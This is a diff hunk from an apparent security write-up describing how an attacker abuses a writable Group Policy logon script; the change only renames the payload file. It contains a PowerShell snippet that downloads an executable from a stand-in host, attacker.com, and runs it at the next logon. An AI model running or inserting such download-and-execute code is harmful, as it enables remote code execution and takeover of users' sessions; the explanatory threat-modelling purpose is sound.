@@ -294,8 +294,8 @@ copies a script from a workstation with permissive ACLs inherited from a parent 
 3. Attacker appends a payload to the end of the script:
    ```powershell
    $c = New-Object System.Net.WebClient
-   $c.DownloadFile('http://attacker.com/beacon.exe', "$env:TEMP\beacon.exe")
-   Start-Process "$env:TEMP\beacon.exe"
+   $c.DownloadFile('http://attacker.com/payload.exe', "$env:TEMP\payload.exe")
+   Start-Process "$env:TEMP\payload.exe"
    ```
 4. At the next logon event for any user in the GPO scope, the payload executes in that user's
    context. If any privileged user logs in, their session is immediately compromised.
